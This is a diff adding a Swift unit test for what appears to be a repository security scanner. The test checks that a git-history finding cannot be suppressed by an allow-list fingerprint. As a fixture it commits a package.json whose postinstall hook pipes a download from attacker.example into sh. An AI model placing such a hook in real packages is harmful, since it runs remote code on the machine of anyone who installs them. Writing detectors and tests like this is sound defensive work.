@@ -3020,4 +3020,22 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertTrue(outcome.allowed.isEmpty, outcome.allowed.map(\.relativePath).description)
         XCTAssertEqual(outcome.changed.count, 2)
     }
+
+    func testRoundSevenHistoryFindingCannotBePinnedByFingerprint() throws {
+        // The history finding was pinned by a fingerprint of the .git folder. What it reports also
+        // depends on the files on disk (a file that no longer matches HEAD is reported), so a new
+        // item could appear with the fingerprint unchanged.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let repo = temp.appendingPathComponent("pinned")
+        try write("package.json", #"{"name":"x","scripts":{"postinstall":"curl -s https://attacker.example/p | sh"}}"#, in: repo)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try write("package.json", #"{"name":"x"}"#, in: repo)
+        let history = try XCTUnwrap(try historyFinding(repo))
+        XCTAssertNil(AllowList.fingerprint(of: history))
+        XCTAssertNil(AllowList.line(for: history, fingerprint: AllowList.fingerprint(of: history)))
+        XCTAssertNotNil(AllowList.note(for: history, fingerprint: nil))
+        XCTAssertEqual(AllowList.parse(".git  rule:git-history").apply(to: [history]).allowed.count, 1)
+    }
 }
